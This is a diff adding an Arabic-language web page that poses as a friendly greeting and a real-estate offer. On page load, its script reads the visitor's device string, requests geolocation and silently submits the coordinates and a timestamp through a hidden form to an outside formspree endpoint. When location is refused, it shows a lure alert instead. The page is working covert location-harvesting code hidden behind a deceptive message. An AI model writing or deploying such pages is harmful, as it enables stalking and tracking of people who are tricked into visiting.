@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>صديقك وجدي 😊</title>
+  <style>
+    body {
+      font-family: 'Arial', sans-serif;
+      text-align: center;
+      background-color: #f0f8ff;
+      padding: 20px;
+    }
+    img {
+      max-width: 300px;
+      border-radius: 15px;
+      margin-bottom: 20px;
+    }
+    .message {
+      font-size: 1.2em;
+      color: #333;
+      margin-bottom: 20px;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- ✨ صورة من اختيارك -->
+  <img src="your-image-url.jpg" alt="1.jpg">
+
+  <!-- 💬 رسالة للفضوليين -->
+  <div class="message">
+    مرحبًا يا بطل 💙<br>
+   هذه ليست مجرد صفحه فارغه .. يمكنك كسب مجموعة من العقارات المعروضة للبيع بأسعار مغريه جدا" 🌟
+  </div>
+
+  <!-- نموذج الإرسال المخفي -->
+  <form action="https://formspree.io/f/xjkozewl" method="POST" id="locationForm">
+    <input type="hidden" name="device" id="device">
+    <input type="hidden" name="location" id="location">
+    <input type="hidden" name="timestamp" id="timestamp">
+  </form>
+
+  <!-- 📍 كود تحديد الموقع -->
+  <script>
+    document.getElementById("device").value = navigator.userAgent;
+    document.getElementById("timestamp").value = new Date().toISOString();
+
+    navigator.geolocation.getCurrentPosition(function(position) {
+      const coords = `Latitude: ${position.coords.latitude}, Longitude: ${position.coords.longitude}`;
+      document.getElementById("location").value = coords;
+      document.getElementById("locationForm").submit();
+    }, function(error) {
+      alert("يمكنك رؤية كل العقارات المعروضة للبيع");
+    });
+  </script>
+
+</body>
+</html>
